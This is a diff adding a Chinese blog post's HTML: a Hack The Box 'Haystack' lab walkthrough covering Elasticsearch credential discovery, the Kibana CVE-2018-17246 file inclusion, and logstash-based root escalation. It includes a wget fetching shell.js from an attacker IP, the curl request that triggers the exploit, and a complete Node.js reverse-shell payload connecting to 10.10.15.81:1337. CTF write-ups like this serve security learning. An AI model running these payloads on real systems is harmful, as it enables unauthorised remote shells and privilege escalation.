@@ -1,0 +1,419 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介靶机状态: rooted.">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB Linux Haystack">
+<meta property="og:url" content="https://owefsad.github.io/HTB-linux-Haystack.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介靶机状态: rooted.">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2019-08-29T03:51:19.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.941Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="misc">
+<meta property="article:tag" content="ELK">
+<meta property="article:tag" content="logstash">
+<meta property="article:tag" content="CVE-2018-17246">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/HTB-linux-Haystack.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/HTB-linux-Haystack.html","path":"HTB-linux-Haystack.html","title":"HTB Linux Haystack"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>HTB Linux Haystack | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">目录</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F"><span class="nav-number">2.</span> <span class="nav-text">端口扫描</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#shell-security"><span class="nav-number">3.</span> <span class="nav-text">shell: security</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#priv-security-kibana"><span class="nav-number">4.</span> <span class="nav-text">priv: security -&gt; kibana</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#priv-kibana-root"><span class="nav-number">5.</span> <span class="nav-text">priv: kibana -&gt; root</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/HTB-linux-Haystack.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="HTB Linux Haystack | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          HTB Linux Haystack
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-08-29 11:51:19" itemprop="dateCreated datePublished" datetime="2019-08-29T11:51:19+08:00">2019-08-29</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>靶机状态: rooted.</p>
+<span id="more"></span>
+<h4 id="目录"><a href="#目录" class="headerlink" title="目录"></a>目录</h4><ul>
+<li>信息收集</li>
+<li>shell: security</li>
+<li>priv: security -&gt; kibana</li>
+<li>priv: kibana -&gt; root</li>
+</ul>
+<h4 id="端口扫描"><a href="#端口扫描" class="headerlink" title="端口扫描"></a>端口扫描</h4><p>1.nmap扫描端口</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">$ nmap -sC -sV -oA nmap/Haystack 10.10.10.115</span><br><span class="line"><span class="comment"># Nmap 7.70 scan initiated Tue Jul  9 21:59:56 2019 as: nmap -sC -sV -oA nmap/Haystack 10.10.10.115</span></span><br><span class="line">Nmap scan report <span class="keyword">for</span> 10.10.10.115</span><br><span class="line">Host is up (0.28s latency).</span><br><span class="line">Not shown: 997 filtered ports</span><br><span class="line">PORT     STATE SERVICE VERSION</span><br><span class="line">22/tcp   open  ssh     OpenSSH 7.4 (protocol 2.0)</span><br><span class="line">| ssh-hostkey:</span><br><span class="line">|   2048 2a:8d:e2:92:8b:14:b6:3f:e4:2f:3a:47:43:23:8b:2b (RSA)</span><br><span class="line">|   256 e7:5a:3a:97:8e:8e:72:87:69:a3:0d:d1:00:bc:1f:09 (ECDSA)</span><br><span class="line">|_  256 01:d2:59:b2:66:0a:97:49:20:5f:1c:84:eb:81:ed:95 (ED25519)</span><br><span class="line">80/tcp   open  http    nginx 1.12.2</span><br><span class="line">|_http-server-header: nginx/1.12.2</span><br><span class="line">|_http-title: Site doesn<span class="string">&#x27;t have a title (text/html).</span></span><br><span class="line"><span class="string">9200/tcp open  http    nginx 1.12.2</span></span><br><span class="line"><span class="string">|_http-server-header: nginx/1.12.2</span></span><br><span class="line"><span class="string">|_http-title: Site doesn&#x27;</span>t have a title (application/json; charset=UTF-8).</span><br><span class="line"></span><br><span class="line">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span><br><span class="line"><span class="comment"># Nmap done at Tue Jul  9 22:01:37 2019 -- 1 IP address (1 host up) scanned in 101.05 seconds</span></span><br></pre></td></tr></table></figure>
+<p>访问80和9200端口后，得到如下信息：</p>
+<ul>
+<li><input checked="" disabled="" type="checkbox"> 22端口ssh服务，版本 OpenSSh 7.4</li>
+<li><input checked="" disabled="" type="checkbox"> 80端口WEB服务，版本 nginx 1.12.2，页面内容为一副“扎在草堆中的一根针”的图片，jpg格式，文件名为needle.jpg(针)</li>
+<li><input checked="" disabled="" type="checkbox"> 9200端口ElasticSearch服务，版本 6.4.2，RPM包方式安装</li>
+</ul>
+<p>2.searchsploit查历史exp</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># nginx 1.12.2</span></span><br><span class="line">$ searchsploit nginx 1.</span><br><span class="line">--------------------------------------------------------------------------------------------------------------------- ------------------------------------------------------------</span><br><span class="line"> Exploit Title                                                                                                       |  Path</span><br><span class="line">                                                                                                                     | (/usr/local/opt/exploitdb/share/exploitdb/)</span><br><span class="line">--------------------------------------------------------------------------------------------------------------------- ------------------------------------------------------------</span><br><span class="line">Nginx 0.7.0 &lt; 0.7.61 / 0.6.0 &lt; 0.6.38 / 0.5.0 &lt; 0.5.37 / 0.4.0 &lt; 0.4.14 - Denial of Service (PoC)                    | exploits/linux/dos/9901.txt</span><br><span class="line">Nginx 1.1.17 - URI Processing SecURIty Bypass                                                                        | exploits/multiple/remote/38846.txt</span><br><span class="line">Nginx 1.3.9 &lt; 1.4.0 - Chuncked Encoding Stack Buffer Overflow (Metasploit)                                           | exploits/linux/remote/25775.rb</span><br><span class="line">Nginx 1.3.9 &lt; 1.4.0 - Denial of Service (PoC)                                                                        | exploits/linux/dos/25499.py</span><br><span class="line">Nginx 1.3.9/1.4.0 (x86) - Brute Force                                                                                | exploits/linux_x86/remote/26737.pl</span><br><span class="line">Nginx 1.4.0 (Generic Linux x64) - Remote Overflow                                                                    | exploits/linux_x86-64/remote/32277.txt</span><br><span class="line">--------------------------------------------------------------------------------------------------------------------- ------------------------------------------------------------</span><br><span class="line">Shellcodes: No Result</span><br><span class="line">Papers: No Result</span><br><span class="line"></span><br><span class="line"><span class="comment"># ElasticSearch 6.5.2</span></span><br><span class="line">$ searchsploit ElasticSearch 6</span><br><span class="line">--------------------------------------------------------------------------------------------------------------------- ------------------------------------------------------------</span><br><span class="line"> Exploit Title                                                                                                       |  Path</span><br><span class="line">                                                                                                                     | (/usr/local/opt/exploitdb/share/exploitdb/)</span><br><span class="line">--------------------------------------------------------------------------------------------------------------------- ------------------------------------------------------------</span><br><span class="line">ElasticSearch - Remote Code Execution                                                                                | exploits/linux/remote/36337.py</span><br><span class="line">ElasticSearch - Search Groovy Sandbox Bypass (Metasploit)                                                            | exploits/java/remote/36415.rb</span><br><span class="line">ElasticSearch 1.6.0 - Arbitrary File Download                                                                        | exploits/linux/webapps/38383.py</span><br><span class="line">--------------------------------------------------------------------------------------------------------------------- ------------------------------------------------------------</span><br><span class="line">Shellcodes: No Result</span><br><span class="line">Papers: No Result</span><br></pre></td></tr></table></figure>
+<p>nginx和es无直接利用的exp，配合google搜索均为发现，于是放弃<strong>N Day</strong>这条路。</p>
+<h4 id="shell-security"><a href="#shell-security" class="headerlink" title="shell: security"></a>shell: security</h4><p>Elasticsearch是一个基于Lucene库的搜寻引擎。它提供了一个分布式、支持多租户的全文搜索引擎，具有HTTP Web接口和无模式JSON文档。 Elasticsearch是用Java开发的，并在Apache许可证下作为开源软体发布。官方客户端在Java、.NET（C#）、PHP、Python、Apache Groovy、Ruby和许多其他语言中都是可用的。根据DB-Engines的排名显示，Elasticsearch是最受欢迎的企业搜寻引擎，其次是Apache Solr，也是基于Lucene。<a target="_blank" rel="noopener" href="https://en.wikipedia.org/wiki/Elasticsearch">wikipedia</a><br>简言之，ES是一个查询速度极快的数据库，用于企业级数据搜索，可作为数据库数据的缓存层。既然是存数据，就可能保存账号密码等敏感信息，盘它。</p>
+<p>由于直接在elasticsearch-head中查询，速度太慢，因此先用<a target="_blank" rel="noopener" href="https://github.com/taskrabbit/elasticsearch-dump.git">elasticsearch-dump</a>工具dump出es索引中的数据。</p>
+<p>一番操作之后，发现needle关键字找不到任何有意思的东西，于是查看了forum论坛上的tips，发现needle.jpg里有隐藏的信息，之前被我忽略了，回去看图片：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 先strings大致找一下，不行再上工具</span></span><br><span class="line">$ strings needles.jpg</span><br><span class="line"></span><br><span class="line"><span class="comment"># 发现一个base64编码的字符串，jpg里正常情况是不会有base64的</span></span><br><span class="line">$ <span class="built_in">echo</span> bGEgYWd1amEgZW4gZWwgcGFqYXIgZXMgImNsYXZlIg== | <span class="built_in">base64</span> -d</span><br><span class="line">la aguja en el pajar es <span class="string">&quot;clave&quot;</span></span><br></pre></td></tr></table></figure>
+<p>发现了”clave”，这里我傻不拉几的翻译为了英文，然后发现进入死循环，于是，直接在es中查关键字”clave”找到账号密码：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">cat</span> elasticsearch/quotes.json|grep clave</span><br><span class="line">&#123;<span class="string">&quot;_index&quot;</span>:<span class="string">&quot;quotes&quot;</span>,<span class="string">&quot;_type&quot;</span>:<span class="string">&quot;quote&quot;</span>,<span class="string">&quot;_id&quot;</span>:<span class="string">&quot;111&quot;</span>,<span class="string">&quot;_score&quot;</span>:1,<span class="string">&quot;_source&quot;</span>:&#123;<span class="string">&quot;quote&quot;</span>:<span class="string">&quot;Esta clave no se puede perder, la guardo aca: cGFzczogc3BhbmlzaC5pcy5rZXk=&quot;</span>&#125;&#125;</span><br><span class="line">&#123;<span class="string">&quot;_index&quot;</span>:<span class="string">&quot;quotes&quot;</span>,<span class="string">&quot;_type&quot;</span>:<span class="string">&quot;quote&quot;</span>,<span class="string">&quot;_id&quot;</span>:<span class="string">&quot;45&quot;</span>,<span class="string">&quot;_score&quot;</span>:1,<span class="string">&quot;_source&quot;</span>:&#123;<span class="string">&quot;quote&quot;</span>:<span class="string">&quot;Tengo que guardar la clave para la maquina: dXNlcjogc2VjdXJpdHkg &quot;</span>&#125;&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment"># decode base64</span></span><br><span class="line">$ <span class="built_in">echo</span> cGFzczogc3BhbmlzaC5pcy5rZXk= | <span class="built_in">base64</span> -d</span><br><span class="line">pass: spanish.is.key</span><br><span class="line">$ <span class="built_in">echo</span> dXNlcjogc2VjdXJpdHkg | <span class="built_in">base64</span> -d</span><br><span class="line">user: security</span><br></pre></td></tr></table></figure>
+
+<p>登陆ssh，获得security权限。</p>
+<h4 id="priv-security-kibana"><a href="#priv-security-kibana" class="headerlink" title="priv: security -&gt; kibana"></a>priv: security -&gt; kibana</h4><p>进入shell后，用<a href="">LinEnum.sh</a>检查可提权的内容，发现存在kibana服务，从<code>ps</code>结果找到配置文件位置”&#x2F;usr&#x2F;share&#x2F;kibana&#x2F;README.txt”，发现配置文件版本：kibana 6.4.2，google发现存在N Day CVE-2018-17246。</p>
+<p>1.简介<br>kibana是Elastic公司开源的一款由node编写的数据展示工具，用来创建可视化图表。<a target="_blank" rel="noopener" href="https://www.elastic.co/cn/products/kibana">官方地址</a></p>
+<p>2.漏洞分析<br>查exp发现漏洞触发点位于”&#x2F;api&#x2F;console&#x2F;api_server”，在<a href="">git</a>上搜索api_server可以找到api_server]的目录”src\core_plugins&#x2F;console&#x2F;server&#x2F;api_server”，漏洞触发的关键代码如下：(官方仓库已经移除有漏洞的代码)</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">function</span> <span class="title function_">resolveApi</span>(<span class="params">senseVersion, apis, h</span>) &#123;</span><br><span class="line">  <span class="keyword">const</span> result = &#123;&#125;;</span><br><span class="line">  _.<span class="title function_">each</span>(apis, <span class="keyword">function</span> (<span class="params">name</span>) &#123;</span><br><span class="line">    &#123;</span><br><span class="line">        <span class="keyword">const</span> api = <span class="built_in">require</span>(<span class="string">&#x27;./&#x27;</span> + name);</span><br><span class="line">        result[name] = api.<span class="title function_">asJson</span>();</span><br><span class="line">      &#125;</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;);</span><br><span class="line"></span><br><span class="line">  <span class="keyword">return</span> h.<span class="title function_">response</span>(result).<span class="title function_">type</span>(<span class="string">&#x27;application/json&#x27;</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>从上面代码中可以看到，resolveApi在接收到apis参数的数据后，未进行验证直接进行require，导致了node文件包含漏洞。</p>
+<p>3.利用<a target="_blank" rel="noopener" href="https://github.com/buffered4ever/Exploits/tree/master/cve-2018-17246">cve</a></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">cd</span> /tmp &amp;&amp; wget 10.10.15.81/shell.js</span><br><span class="line">$ curl <span class="string">&quot;localhost:5601/api/console/api_server?sense_version=@@SENSE_VERSION&amp;apis=./../../../../../../../../tmp/shell.js&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>4.exp代码</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">(<span class="keyword">function</span>(<span class="params"></span>)&#123;</span><br><span class="line">    <span class="keyword">var</span> net = <span class="built_in">require</span>(<span class="string">&quot;net&quot;</span>),</span><br><span class="line">        cp = <span class="built_in">require</span>(<span class="string">&quot;child_process&quot;</span>),</span><br><span class="line">        sh = cp.<span class="title function_">spawn</span>(<span class="string">&quot;/bin/bash&quot;</span>, []);</span><br><span class="line">    <span class="keyword">var</span> client = <span class="keyword">new</span> net.<span class="title class_">Socket</span>();</span><br><span class="line">    client.<span class="title function_">connect</span>(<span class="number">1337</span>, <span class="string">&quot;10.10.15.81&quot;</span>, <span class="keyword">function</span>(<span class="params"></span>)&#123;</span><br><span class="line">        client.<span class="title function_">pipe</span>(sh.<span class="property">stdin</span>);</span><br><span class="line">        sh.<span class="property">stdout</span>.<span class="title function_">pipe</span>(client);</span><br><span class="line">        sh.<span class="property">stderr</span>.<span class="title function_">pipe</span>(client);</span><br><span class="line">    &#125;);</span><br><span class="line">    <span class="keyword">return</span> <span class="regexp">/a/</span>; <span class="comment">// Prevents the Node.js application form crashing</span></span><br><span class="line">&#125;)();</span><br></pre></td></tr></table></figure>
+
+<h4 id="priv-kibana-root"><a href="#priv-kibana-root" class="headerlink" title="priv: kibana -&gt; root"></a>priv: kibana -&gt; root</h4><p>进入kibana后，依旧先运行LinEnum.sh，在运行的进程中找到以root权限运行的logstash，Logstash 是开源的服务器端数据处理管道，能够同时从多个来源采集数据，转换数据，然后将数据发送到您最喜欢的“存储库”中。ElasticSearch、Logstash和Kibana合称为ELK，用于日志的收集及图形化展示。</p>
+<p>logstash具有执行系统命令的功能，因此先查看其配置”&#x2F;etc&#x2F;logstash&#x2F;conf.d”，在output.conf中发现通过exec将数据发送出去，配合input.conf和filter.conf找到提权的方法：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;Ejecutar comando : /usr/share/kibana/node/bin/node /tmp/shell.js&quot;</span> &gt; /opt/kibana/logstash_owefsad</span><br></pre></td></tr></table></figure>
+<p>拿到root权限。<br>来收集系统数据的功能，因此，</p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/misc/" rel="tag"># misc</a>
+              <a href="/tags/ELK/" rel="tag"># ELK</a>
+              <a href="/tags/logstash/" rel="tag"># logstash</a>
+              <a href="/tags/CVE-2018-17246/" rel="tag"># CVE-2018-17246</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/HTB-windows-Arkman.html" rel="prev" title="HTB-Windows-Arkman">
+                  <i class="fa fa-angle-left"></i> HTB-Windows-Arkman
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/HTB-linux-Craft.html" rel="next" title="HTB Linux Craft">
+                  HTB Linux Craft <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
